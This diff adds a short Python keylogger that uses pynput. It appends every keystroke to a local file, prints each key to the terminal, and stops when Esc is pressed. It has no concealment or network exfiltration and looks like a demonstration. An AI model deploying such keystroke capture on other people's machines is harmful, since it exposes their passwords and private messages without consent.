@@ -1,0 +1,22 @@
+from pynput import keyboard
+
+log_file = "keylog.txt"
+
+def on_press(key):
+    try:
+        with open(log_file, "a") as f:
+            f.write(f"{key.char}")
+        print(f"Key pressed: {key.char}")   # show in terminal
+    except AttributeError:
+        with open(log_file, "a") as f:
+            f.write(f"[{key}]")
+        print(f"Special key pressed: {key}")  # show in terminal
+
+def on_release(key):
+    if key == keyboard.Key.esc:
+        print("Exiting keylogger...")
+        return False  # stop listener
+
+# This keeps program running until Esc is pressed
+with keyboard.Listener(on_press=on_press, on_release=on_release) as listener:
+    listener.join()
